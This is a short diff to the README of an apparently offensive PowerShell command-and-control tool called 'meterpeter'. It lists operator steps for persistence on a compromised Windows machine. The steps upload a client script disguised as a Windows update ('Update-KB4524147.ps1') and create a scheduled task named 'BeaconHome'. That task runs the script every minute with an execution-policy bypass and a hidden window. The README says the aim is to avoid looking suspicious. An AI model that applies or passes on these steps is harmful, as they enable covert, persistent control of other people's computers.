@@ -78,15 +78,13 @@ on your machines without looking suspicious, that's the reason why we tend to co
 1º - **`:meterpeter> upload`**<= Use meterpeter upload function.<br />
 2º - **` - Upload Local File: Update-KB4524147.ps1`**<= upload Client.ps1 to TMP folder<br /><br />
 
-
 3º - **`:meterpeter:Adv:Task> create`**<= Create a new remote task.<br />
 4º - **` - Input TaskName to create: BeaconHome`** <= TaskName to be Created.<br />
 5º - **` - Input Interval (in minuts): 1`** <= beacon Home with 1 minute of interval.<br />
 6º - **` - Task Duration (from 1 TO 9 Hours): 1`** <= Remote Task duration.<br />
-7º - **` - Input Command|Binary Path: powershell.exe -exec Bypass -w 1 -File C:\Users\pedro\AppData\Local\Temp\Update-KB4524147.ps1`**<br /><br />
+7º - **` - Input Command|Binary Path: powershell -exec Bypass -w 1 -File C:\Users\pedro\AppData\Local\Temp\Update-KB4524147.ps1`**<br /><br />
 
-
-8º - **`:meterpeter> exit`** <= Exit meterpeter C2 and put it on Listenner Mode<br />
+8º - **`:meterpeter> exit`** <= Exit meterpeter C2 and put it on Listenner Mode (use the same **`IP|Port|Obfuscation`**)<br />
 
 
 
